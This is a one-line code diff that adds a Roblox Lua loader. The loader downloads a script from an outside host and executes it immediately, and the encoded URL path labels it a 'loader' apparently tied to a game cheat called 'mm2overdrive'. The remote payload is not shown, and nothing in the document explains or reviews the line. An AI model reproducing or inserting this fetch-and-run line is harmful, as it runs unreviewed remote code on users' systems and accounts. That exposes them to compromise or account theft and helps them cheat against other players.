@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjY2NzFjMGU4LWIwOTEtNGJjNS1hYjdlLTY5Y2ZlZmEzYzJlZCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJtbTJvdmVyZHJpdmUifX0"))()
